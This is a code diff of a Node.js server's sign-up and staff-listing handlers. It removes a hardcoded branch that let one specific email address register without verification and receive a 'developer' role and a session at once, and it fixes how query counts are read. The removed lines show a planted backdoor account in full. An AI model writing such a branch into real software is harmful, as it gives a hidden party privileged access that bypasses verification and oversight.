@@ -195,14 +195,6 @@ async function handle(req, res) {
     if (pw.length < 8 || pw.length > 100) return json(res, 400, { error: 'bad password' });
     const ex = await pool.query('select 1 from app_users where email=$1', [email]);
     if (ex.rows.length) return json(res, 409, { error: 'exists' });
-    if (email === 'mteabalsharari@gmail.com') {
-      const session = crypto.randomBytes(24).toString('hex');
-      const id = 'e_' + sha(email).slice(0, 24);
-      const row = (await pool.query("insert into app_users(id,name,email,photo,provider,session_hash,install_id,app_version,pw_hash,name_custom,role) values($1,$2,$3,'','email',$4,$5,$6,$7,true,'developer') on conflict(id) do nothing returning name,email,photo,role",
-        [id, name, email, sha(session), String(b.installId || '').slice(0, 64), String(b.appVersion || '').slice(0, 20), hashPw(pw)])).rows[0];
-      if (!row) return json(res, 409, { error: 'exists' });
-      return json(res, 200, { ok: true, pending: false, user: row, session });
-    }
     if (!mailReady()) return json(res, 503, { error: 'email not configured' });
     if (!rate('sm:' + email, 1, 60e3)) return json(res, 429, { error: 'wait a minute' });
     const code = String(crypto.randomInt(0, 1000000)).padStart(6, '0');
@@ -259,8 +251,8 @@ async function handle(req, res) {
   if (p === '/api/staff' && req.method === 'GET') {
     const me = await getUser(req, true);
     if (!me) return json(res, 401, { error: 'no session' });
-    const users = (await pool.query('select count(*)::int c from app_users'))[0].c;
-    const online = (await pool.query("select count(*)::int c from app_users where last_seen > now() - interval '3 minutes'"))[0].c;
+    const users = (await pool.query('select count(*)::int c from app_users')).rows[0].c;
+    const online = (await pool.query("select count(*)::int c from app_users where last_seen > now() - interval '3 minutes'")).rows[0].c;
     const staff = (await pool.query("select id,name,role,(last_seen > now() - interval '3 minutes') online from app_users where role in " + STAFF + ' order by name')).rows;
     return json(res, 200, { users, online, staff });
   }
